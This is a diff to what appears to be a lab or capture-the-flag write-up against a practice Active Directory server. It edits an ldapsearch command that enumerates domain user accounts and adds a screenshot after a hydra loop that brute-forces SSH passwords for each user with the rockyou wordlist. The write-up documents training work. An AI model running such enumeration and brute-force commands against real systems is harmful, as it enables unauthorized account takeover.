@@ -162,9 +162,9 @@ I would recommend that you look at the output without the grep commands so you c
 
 Copy your output and save it to a text file called users2.txt.
 
-`ldapsearch -x -b "dc=prettysafeelectronics,dc=io" -H ldap://172.16.30.55 -D "cn=playerone,cn=Users,dc=prettysafeelectronics,dc=io" -W "(objectclass=User)" | grep sAMAccountName | grep -v $\$`
+`ldapsearch -x -b "dc=prettysafeelectronics,dc=io" -H ldap://172.16.30.55 -D "cn=playerone,cn=Users,dc=prettysafeelectronics,dc=io" -W "(objectclass=User)" | grep sAMAccountName | grep -v "$\$\|sshd\|sshd_server"`
 
-![image](https://user-images.githubusercontent.com/94591811/172062941-27d6faad-b7c7-440a-99cc-2c3f0eeed25d.png)
+![image](https://user-images.githubusercontent.com/94591811/172065215-d6813bab-bf92-43e1-a377-ec7a11812952.png)
 
 Next, I had to see what ports to exploit for the AD server using Nmap.
 
@@ -178,3 +178,4 @@ Run our command in a loop using our user list:
 
 `while read i; do echo -e ${i};hydra -t 4 -f -l ${i} -P rockyou.txt ssh://172.16.30.55;done<users2.txt`
 
+![image](https://user-images.githubusercontent.com/94591811/172065352-fef86afb-be21-468c-a1cd-c8e4f98dd23d.png)
